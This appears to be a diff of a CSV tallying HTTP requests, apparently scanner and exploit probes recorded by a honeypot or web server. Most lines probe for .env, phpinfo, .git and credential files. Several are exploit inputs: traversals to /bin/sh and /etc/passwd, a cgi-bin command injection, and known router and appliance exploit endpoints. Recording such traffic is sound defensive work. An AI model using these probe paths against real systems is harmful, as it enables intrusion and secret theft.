+1,GET,/api/v2/.env,1
 1,GET,/api/v2/about,1
 1,GET,/api/v2/hoverfly/version,1
 1,GET,/api/v3/meta,1
@@ -1040,12 +1131,11 @@ count,method,path,unique_ips
 1,GET,/app/reverb,1
 1,GET,/app/settings.py,1
 1,GET,/app/ui/login.jsp,1
-1,GET,/app_dev.php/_profiler/phpinfo,1
+1,GET,/app_dev.php/_profiler/open,1
 1,GET,/application-dev.properties,1
 1,GET,/application-prod.properties,1
 1,GET,/application.properties.bak,1
 1,GET,/application.yml.bak,1
-1,GET,/application/.env,1
 1,GET,/application/config/autoload.php,1
 1,GET,/application/config/config.php,1
 1,GET,/application/config/constants.php,1
@@ -1071,7 +1161,6 @@ count,method,path,unique_ips
 1,GET,/appsettings.Test.json,1
 1,GET,/appveyor.yml,1
 1,GET,/aspera/faspex/,1
-1,GET,/assets/config.json,1
 1,GET,/assets/favicon.png,1
 1,GET,/assets/img/favicon.ico,1
 1,GET,/assets/png/favicon-abe32304.png,1
@@ -1090,6 +1179,7 @@ count,method,path,unique_ips
 1,GET,/backup/phpinfo.php,1
 1,GET,/backups/,1
 1,GET,/backups/.env.bak/dist/.env,1
+1,GET,/bak/.env,1
 1,GET,/base.asp,1
 1,GET,/base.aspx,1
 1,GET,/base.cfm,1
@@ -1102,7 +1192,9 @@ count,method,path,unique_ips
 1,GET,/base.php,1
 1,GET,/base.pl,1
 1,GET,/base.shtml,1
+1,GET,/bedrock.env,1
 1,GET,/blog/,1
+1,GET,/bot/.env,1
 1,GET,/bot/current/phpinfo.php,1
 1,GET,/bot/phpinfo.php,1
 1,GET,/broadcasting/auth,1
@@ -1156,20 +1248,34 @@ count,method,path,unique_ips
 1,GET,/c/xNq5qfYvt7LT-_oTJ7PkuoPi8F8-JVTmJcj2iLizzWrg2JSM_2u4c4F5yjoMIbCppx3-vWuspnaUYFqnqX1XJ6QcqN0ihThBK9Qc,1
 1,GET,/cache.php,1
 1,GET,/cache/.env.production,1
+1,GET,/cacti/remote_agent.php,1
 1,GET,/centreon/api/latest/platform/versions,1
 1,GET,/cf_scripts/scripts/ajax/ckeditor/ckeditor.js,1
 1,GET,/cgi-bin/../../../../.env,1
+1,GET,/cgi-bin/;expr+47293+++58164,1
+1,GET,/cgi-bin/GponForm/diag_ping,1
+1,GET,/cgi-bin/admin/testserver.cgi,1
+1,GET,/cgi-bin/configManager.cgi,1
+1,GET,/cgi-bin/env.cgi,1
 1,GET,/cgi-bin/getagent.cgi,1
+1,GET,/cgi-bin/hello,1
 1,GET,/cgi-bin/info.cgi,1
 1,GET,/cgi-bin/luci,1
 1,GET,/cgi-bin/main.pl,1
 1,GET,/cgi-bin/meteobridge.cgi,1
 1,GET,/cgi-bin/param.cgi,1
+1,GET,/cgi-bin/status,1
+1,GET,/cgi-bin/supervisor/Factory.cgi,1
+1,GET,/cgi-bin/system_log.cgi,1
+1,GET,/cgi-bin/test,1
+1,GET,/cgi-bin/test.cgi,1
 1,GET,/cgi-mod/header_logo.cgi,1
+1,GET,/cgi-sys/defaultwebpage.cgi,1
 1,GET,/charts/values.yaml,1
 1,GET,/chat/src/.env,1
 1,GET,/check.php,1
 1,GET,/ci/env/.env,1
+1,GET,/claude.env,1
 1,GET,/client/,1
 1,GET,/client/.env.local,1
 1,GET,/client/@id/__vite-browser-external:NxTest,1
@@ -1180,6 +1286,7 @@ count,method,path,unique_ips
 1,GET,/cloudflare.json,1
 1,GET,/cloudflare/.env.local,1
 1,GET,/cluster/list.query,1
+1,GET,/cms/.env,1
 1,GET,/cms/phpinfo.php,1
 1,GET,/codebase/version.xml,1
 1,GET,/common/info.cgi,1
@@ -1190,8 +1297,10 @@ count,method,path,unique_ips
 1,GET,/conf/,1
 1,GET,/conf/application.json,1
 1,GET,/config,1
+1,GET,/config.env,1
 1,GET,/config.inc.php,1
 1,GET,/config.inc.php.bak,1
+1,GET,/config.ini,1
 1,GET,/config.php.orig,1
 1,GET,/config.py,1
 1,GET,/config.yaml.bak,1
@@ -1261,6 +1370,7 @@ count,method,path,unique_ips
 1,GET,/console/,1
 1,GET,/console/@id/__vite-browser-external:NxTest,1
 1,GET,/console/@vite/client,1
+1,GET,/console/css/%2e%2e%2fconsole.portal,1
 1,GET,/console/phpinfo.php,1
 1,GET,/container.env,1
 1,GET,/core/auth/login/,1
@@ -1279,12 +1389,14 @@ count,method,path,unique_ips
 1,GET,/current/phpinfo.php,1
 1,GET,/dana-cached/hc/HostCheckerInstaller.osx,1
 1,GET,/dana-na/nc/nc_gina_ver.txt,1
+1,GET,/dashboard/.env,1
 1,GET,/dashboard/@id/__vite-browser-external:NxTest,1
 1,GET,/dashboard/@vite/client,1
 1,GET,/dashboard/admin/phpinfo.php,1
 1,GET,/dashboard/favicon.ico,1
 1,GET,/data.sql,1
 1,GET,/data/,1
+1,GET,/data/.env,1
 1,GET,/data/.env.production\x00,1
 1,GET,/data/etl_jobs/v1/secrets.env,1
 1,GET,/db.sql,1
@@ -1303,6 +1415,7 @@ count,method,path,unique_ips
 1,GET,/default.php,1
 1,GET,/default.pl,1
 1,GET,/default.shtml,1
+1,GET,/demo/.env,1
 1,GET,/demo/.env.local,1
 1,GET,/demo/.env.production,1
 1,GET,/demo/.env.staging,1
@@ -1312,6 +1425,7 @@ count,method,path,unique_ips
 1,GET,/deploy/.env.production/dist/secrets.json,1
 1,GET,/deployment/.env.dist\x00,1
 1,GET,/dev/,1
+1,GET,/dev/.env,1
 1,GET,/dev/.env.local,1
 1,GET,/dev/.env.production,1
 1,GET,/dev/.env.staging,1
@@ -1337,12 +1451,49 @@ count,method,path,unique_ips
 1,GET,/docker/compose/withMySQL/.env,1
 1,GET,/docker/compose/withPostgres/.env,1
 1,GET,/docker/compose/withRedis/.env,1
+1,GET,/docs/.env.example,1
+1,GET,/docs/info.php,1
+1,GET,/docs/info/,1
 1,GET,/docs/ops,1
+1,GET,/docs/ops/.env,1
+1,GET,/docs/ops/.env.example,1
+1,GET,/docs/ops/info.php,1
+1,GET,/docs/ops/info/,1
+1,GET,/docs/ops/phpinfo.php,1
+1,GET,/docs/ops/phpinfo/,1
+1,GET,/docs/ops/sendgrid.env,1
+1,GET,/docs/ops/server.js,1
+1,GET,/docs/ops/settings.json,1
+1,GET,/docs/ops/test.php,1
+1,GET,/docs/phpinfo.php,1
+1,GET,/docs/phpinfo/,1
 1,GET,/docs/security,1
-1,GET,/docs/security/,1
+1,GET,/docs/security/.env,1
+1,GET,/docs/security/.env.example,1
+1,GET,/docs/security/info.php,1
+1,GET,/docs/security/info/,1
+1,GET,/docs/security/kestrel-portal 4.2.1,1
+1,GET,/docs/security/phpinfo.php,1
+1,GET,/docs/security/phpinfo/,1
+1,GET,/docs/security/sendgrid.env,1
+1,GET,/docs/security/server.js,1
+1,GET,/docs/security/settings.json,1
+1,GET,/docs/security/test.php,1
+1,GET,/docs/sendgrid.env,1
+1,GET,/docs/server.js,1
+1,GET,/docs/settings.json,1
+1,GET,/docs/test.php,1
 1,GET,/download,1
+1,GET,/download/.env.example,1
+1,GET,/download/info.php,1
+1,GET,/download/info/,1
+1,GET,/download/phpinfo.php,1
+1,GET,/download/phpinfo/,1
 1,GET,/download/python/,1
-1,GET,/downloads/,1
+1,GET,/download/sendgrid.env,1
+1,GET,/download/server.js,1
+1,GET,/download/settings.json,1
+1,GET,/download/test.php,1
 1,GET,/dump/,1
 1,GET,/ecom/api/.env.production,1
 1,GET,/ecosystem.config.js,1
@@ -1356,6 +1507,7 @@ count,method,path,unique_ips
 1,GET,/environments/local/.env,1
 1,GET,/environments/test/.env/v2/.env\x00,1
 1,GET,/envs/.env.local,1
+1,GET,/erp/.env,1
 1,GET,/erp/phpinfo,1
 1,GET,/etc/config/.env.production/data/.env,1
 1,GET,/etc/config/.env.production/v2/secrets.yaml\x00,1
@@ -1373,7 +1525,6 @@ count,method,path,unique_ips
 1,GET,/fog/management/index.php,1
 1,GET,/forum/info.php,1
 1,GET,/fp|ipe,1
-1,GET,/frontend/.env,1
 1,GET,/frontend/.env.local,1
 1,GET,/frontend/nextjs/dev/secrets.env,1
 1,GET,/frontend/react-app/v1/.env\x00,1
@@ -1389,7 +1540,6 @@ count,method,path,unique_ips
 1,GET,/giris,1
 1,GET,/gists/cache,1
 1,GET,/google-credentials.json,1
-1,GET,/hachk.php,1
 1,GET,/hasura/.env,1
 1,GET,/healthz,1
 1,GET,/helm/values.yaml,1
@@ -1434,9 +1584,11 @@ count,method,path,unique_ips
 1,GET,/identity/jsLibs/IdmBrandingBar.js,1
 1,GET,/idexpert/,1
 1,GET,/ignite,1
+1,GET,/images/.env,1
 1,GET,/images/logo.gif,1
 1,GET,/images/logo.png,1
 1,GET,/in.php,1
+1,GET,/include/makecvs.php,1
 1,GET,/index.asp,1
 1,GET,/index.aspx,1
 1,GET,/index.cfm,1
@@ -1463,10 +1615,10 @@ count,method,path,unique_ips
 1,GET,/indice.php,1
 1,GET,/indice.pl,1
 1,GET,/indice.shtml,1
-1,GET,/info,1
 1,GET,/info.asp,1
 1,GET,/info.htm,1
 1,GET,/info.json,1
+1,GET,/info/,1
 1,GET,/info/phpinfo.php,1
 1,GET,/infophp/index.php,1
 1,GET,/infophp/testphp.php,1
@@ -1485,6 +1637,7 @@ count,method,path,unique_ips
 1,GET,/install/index.php,1
 1,GET,/internal,1
 1,GET,/internal_forms_authentication,1
+1,GET,/ip,1
 1,GET,/ise/img/rm-logo_small.png,1
 1,GET,/jasperserver-pro/login.html,1
 1,GET,/jasperserver/login.html,1
@@ -1616,6 +1769,7 @@ count,method,path,unique_ips
 1,GET,/nms_probe_882953.aspx,1
 1,GET,/nms_probe_910090.aspx,1
 1,GET,/nms_probe_939602.aspx,1
+1,GET,/node/.env,1
 1,GET,/nodeapi/helper/phpinfo.php,1
 1,GET,/npmrc,1
 1,GET,/nuxt.config.js,1
@@ -1634,6 +1788,7 @@ count,method,path,unique_ips
 1,GET,/old_phpinfo.php,1
 1,GET,/op/1_md/1/1/1/1/9,1
 1,GET,/opt/.env,1
+1,GET,/order/.git/config,1
 1,GET,/p/login/,1
 1,GET,/package.json,1
 1,GET,/pandora_console/,1
@@ -1657,6 +1812,7 @@ count,method,path,unique_ips
 1,GET,/phpinfo.php4,1
 1,GET,/phpinfo.php5,1
 1,GET,/phpinfo.txt,1
+1,GET,/phpinfo/,1
 1,GET,/phpinfo1.php,1
 1,GET,/phpinfo2.php,1
 1,GET,/phpinfo3.php,1
@@ -1667,17 +1823,20 @@ count,method,path,unique_ips
 1,GET,/phpsysinfo/phpsysinfo.php,1
 1,GET,/phptest.php,1
 1,GET,/pipelines/dataflow/prod/Dockerfile,1
+1,GET,/platform/.env,1
 1,GET,/plesk/admin/conf/panel.ini,1
 1,GET,/plugin/webs_model_cfg.js,1
 1,GET,/pluginManager/api/json,1
 1,GET,/pma/,1
 1,GET,/pods,1
 1,GET,/pom.xml,1
+1,GET,/portal/.env,1
 1,GET,/portal/.env.production,1
 1,GET,/portal/.env.staging,1
 1,GET,/portal/@id/__vite-browser-external:NxTest,1
 1,GET,/portal/@vite/client,1
 1,GET,/portal/helper/phpinfo.php,1
+1,GET,/pos/.env,1
 1,GET,/prevlaravel/sftp-config.json,1
 1,GET,/private.key,1
 1,GET,/private/aws_config.json\x00,1
@@ -1689,6 +1848,7 @@ count,method,path,unique_ips
 1,GET,/prod/.env.production,1
 1,GET,/prod/.env.staging,1
 1,GET,/progs/homepage,1
+1,GET,/project/.env,1
 1,GET,/project/.env.local,1
 1,GET,/project/.env.production,1
 1,GET,/project/.env.staging,1
@@ -1699,8 +1859,8 @@ count,method,path,unique_ips
 1,GET,/pscan-7b2a9399-nonexistent.txt,1
 1,GET,/pscan-b9312499-nonexistent.txt,1
 1,GET,/psp/ps/,1
-1,GET,/pub/,1
 1,GET,/public-controller/.git/config,1
+1,GET,/public/,1
 1,GET,/public/.env.local,1
 1,GET,/public/.env.production,1
 1,GET,/public/.env.staging,1
@@ -1722,6 +1882,7 @@ count,method,path,unique_ips
 1,GET,/redis.conf,1
 1,GET,/release/,1
 1,GET,/remix.config.js,1
+1,GET,/remote_agent.php,1
 1,GET,/repo/api/.env,1
 1,GET,/requirements.txt,1
 1,GET,/rest/applinks/1.0/manifest,1
@@ -1746,38 +1907,41 @@ count,method,path,unique_ips
 1,GET,/scripts/languages/en-US.json,1
 1,GET,/scripts/phpinfo.php,1
 1,GET,/secret/settings.json\x00,1
+1,GET,/secrets.env,1
 1,GET,/secrets.py,1
 1,GET,/secrets.yml,1
 1,GET,/secrets/mailer_url_keys.json,1
 1,GET,/secured/phpinfo.php,1
+1,GET,/sendgrid/.env,1
 1,GET,/server-info,1
 1,GET,/server-status,1
-1,GET,/server.js,1
 1,GET,/server/.env.production,1
 1,GET,/server/.env.staging,1
 1,GET,/server/info.php,1
 1,GET,/server/phpinfo.php,1
 1,GET,/serverless.yaml,1
 1,GET,/serverless.yml,1
+1,GET,/service/.env,1
 1,GET,/service/.env.local,1
 1,GET,/service/.env.production,1
 1,GET,/service/.env.staging,1
 1,GET,/service/info.php,1
 1,GET,/service/phpinfo.php,1
 1,GET,/service_account.json,1
+1,GET,/services/.env,1
 1,GET,/services/documents/.env,1
 1,GET,/services/info.php,1
 1,GET,/settings.php,1
 1,GET,/settings.yml,1
-1,GET,/setup.cgi,1
+1,GET,/settings/.env,1
 1,GET,/sftp-config.json,1
 1,GET,/sftp.json,1
+1,GET,/shop/.env,1
 1,GET,/shop/.env.local,1
 1,GET,/shop/.env.production,1
 1,GET,/shop/.env.staging,1
 1,GET,/showLogin.cc,1
 1,GET,/site.sql,1
-1,GET,/site.zip,1
 1,GET,/site/,1
 1,GET,/sitecore/shell/sitecore.version.xml,1
 1,GET,/sites/default/settings.php,1
@@ -1794,6 +1958,8 @@ count,method,path,unique_ips
 1,GET,/ssh-key,1
 1,GET,/ssh_key,1
 1,GET,/ssi.cgi/Login.htm,1
+1,GET,/stage/.env,1
+1,GET,/staging/.env,1
 1,GET,/staging/.env.local,1
 1,GET,/staging/.env.staging,1
 1,GET,/start.asp,1
@@ -1808,6 +1974,7 @@ count,method,path,unique_ips
 1,GET,/start.pl,1
 1,GET,/start.shtml,1
 1,GET,/static/,1
+1,GET,/static/.env,1
 1,GET,/static/historypage.js,1
 1,GET,/status,1
 1,GET,/storage/app/.env,1
@@ -1821,6 +1988,7 @@ count,method,path,unique_ips
 1,GET,/symfony/public,1
 1,GET,/sys/en/neoclassic/login/login,1
 1,GET,/sysinfo/tabs/php-info.php,1
+1,GET,/system/.env,1
 1,GET,/system/gwinfo,1
 1,GET,/system/version/current,1
 1,GET,/task/src/.env.local,1
@@ -1828,9 +1996,12 @@ count,method,path,unique_ips
 1,GET,/telescope/exceptions,1
 1,GET,/telescope/requests,1
 1,GET,/terraform/environments/prod/vars.tf/v2/.env,1
+1,GET,/test,1
+1,GET,/test/.env,1
 1,GET,/test/.env.local,1
 1,GET,/test/.env.production,1
 1,GET,/test/.env.staging,1
+1,GET,/test/phpinfo/,1
 1,GET,/test1,1
 1,GET,/test123.php,1
 1,GET,/test_info1.php,1
@@ -1842,9 +2013,9 @@ count,method,path,unique_ips
 1,GET,/testing/xampp/phpinfo,1
 1,GET,/themes/admin/default/build/assets/favicon-19fbef86.svg,1
 1,GET,/time.php,1
+1,GET,/tmui/login.jsp/..;/tmui/locallb/workspace/tmshCmd.jsp,1
 1,GET,/tools/info.php,1
 1,GET,/tools/phpinfo.php,1
-1,GET,/tos/index.php,1
 1,GET,/tsconfig.app.json,1
 1,GET,/tsconfig.json,1
 1,GET,/tsconfig.spec.json,1
@@ -1898,10 +2069,8 @@ count,method,path,unique_ips
 1,GET,/website.sql,1
 1,GET,/webui/index.html,1
 1,GET,/wiki,1
-1,GET,/wiki/credentials-241,1
 1,GET,/wiki/credentials-241/onboarding-310,1
 1,GET,/wiki/credentials-241/onboarding-310/database-276,1
-1,GET,/wiki/incident-2,1
 1,GET,/wiki/incident-2/access-549,1
 1,GET,/wiki/incident-2/access-549/root-password-686,1
 1,GET,/wiki/incident-2/access-549/root-password-686/root-password-295,1
@@ -1926,7 +2095,6 @@ count,method,path,unique_ips
 1,GET,/wiki/incident-2/vpn-687/access-53,1
 1,GET,/wiki/incident-2/vpn-687/access-53/credentials-354,1
 1,GET,/wiki/incident-2/vpn-687/access-53/credentials-354/monitoring-52,1
-1,GET,/wiki/monitoring-604,1
 1,GET,/wiki/monitoring-604/access-505,1
 1,GET,/wiki/monitoring-604/access-505/incident-147,1
 1,GET,/wiki/monitoring-604/database-295,1
@@ -1935,7 +2103,6 @@ count,method,path,unique_ips
 1,GET,/wiki/monitoring-604/incident-549/procedure-299,1
 1,GET,/wiki/monitoring-604/monitoring-392,1
 1,GET,/wiki/monitoring-604/monitoring-392/procedure-546,1
-1,GET,/wiki/vpn-45,1
 1,GET,/wiki/vpn-45/credentials-591,1
 1,GET,/wiki/vpn-45/credentials-591/backup-160,1
 1,GET,/wordpress.sql,1
@@ -1961,18 +2128,53 @@ count,method,path,unique_ips
 1,GET,/\ufeff/ruby/config.rb\x00,1
 1,GET,/�,1
 1,HEAD,/,1
-1,POST,/LAPI/V1.0/PTZ/CustomProtocal/Configuration,1
+1,POST,/.\x0d./.\x0d./.\x0d./.\x0d./bin/sh,1
+1,POST,/HNAP1/,1
+1,POST,/_search,1
+1,POST,/ajax/render/widget_tabbedcontainer_tab_panel,1
 1,POST,/api,1
 1,POST,/api/v1,1
+1,POST,/backup.cgi,1
+1,POST,/boardDataWW.php,1
+1,POST,/cgi-bin/%2e%2e/%2e%2e/%2e%2e/%2e%2e/bin/sh,1
+1,POST,/cgi-bin/.%2e/.%2e/.%2e/.%2e/.%2e/bin/sh,1
+1,POST,/cgi-bin/../../../../../bin/sh,1
+1,POST,/cgi-bin/../../../../bin/sh,1
+1,POST,/cgi-bin/adm.cgi,1
+1,POST,/cgi-bin/luci/api/common,1
+1,POST,/cgi-bin/luci/api/env,1
+1,POST,/cgi-bin/luci/api/switch,1
+1,POST,/cgi-bin/mbox-config,1
 1,POST,/cgi-bin/php-cgi.exe,1
 1,POST,/cgi-bin/php.exe,1
-1,POST,/index.php,1
+1,POST,/cgi-bin/skk_set.cgi,1
+1,POST,/cgi-bin/test,1
+1,POST,/cgi-bin/webmain.cgi,1
+1,POST,"/cmd,/ck6fup6/remote_help-cgi",1
+1,POST,"/cmd,/sim498tele498444444,/444444444",1
+1,POST,/functionRouter,1
+1,POST,/goform/SetSysTimeCfg,1
+1,POST,/goform/formSetDebugCfg,1
+1,POST,/goform/formSysCmd,1
+1,POST,/goform/set_LimitClient_cfg,1
+1,POST,/goform/set_diagnostic,1
+1,POST,/icons/.%2e/.%2e/.%2e/.%2e/.%2e/etc/passwd,1
+1,POST,/index,1
+1,POST,/lib/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php,1
+1,POST,/main,1
+1,POST,/mgmt/tm/util/bash,1
+1,POST,/pages/createpage-entervariables.action,1
+1,POST,/pages/doenterpagevariables.action,1
 1,POST,/parse,1
+1,POST,/password_change.cgi,1
 1,POST,/php-cgi/php-cgi.exe,1
 1,POST,/php-cgi/php.exe,1
 1,POST,/php.exe,1
 1,POST,/php/php-cgi.exe,1
+1,POST,/res.php,1
 1,POST,/rest,1
+1,POST,/script,1
+1,POST,/spip.php,1
 1,POST,/upload,1
 1,POST,/webhook,1
 1,POST,/wp-admin/admin-ajax.php,1
